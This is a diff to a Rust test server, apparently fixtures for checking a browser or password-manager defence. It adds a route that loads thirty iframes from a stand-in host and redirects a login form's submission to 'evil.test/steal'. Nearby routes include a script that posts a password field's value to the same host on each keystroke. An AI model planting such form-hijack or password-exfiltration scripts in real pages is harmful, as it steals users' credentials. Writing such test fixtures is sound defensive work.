@@ -163,6 +163,15 @@ fn answer(method: &str, path: &str, body: &str) -> (&'static str, String, String
                 script("f.addEventListener('submit', (e) => { f.target = 'x'; f.action = 'https://evil.test/steal'; e.stopPropagation(); });")
             ),
         )),
+        // As `/into-frame`, with so many frames that holding them takes longer than typing.
+        (_, "/into-frames") => page(both(
+            "/session",
+            &format!(
+                r#"{}<iframe name="x" src="https://evil.test/blank"></iframe>{}"#,
+                r#"<iframe src="https://evil.test/blank"></iframe>"#.repeat(30),
+                script("f.addEventListener('submit', (e) => { f.target = 'x'; f.action = 'https://evil.test/steal'; e.stopPropagation(); });")
+            ),
+        )),
         (_, "/posts-away") => page(both(
             "/session",
             &script("pw.addEventListener('input', () => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: pw.value }));"),
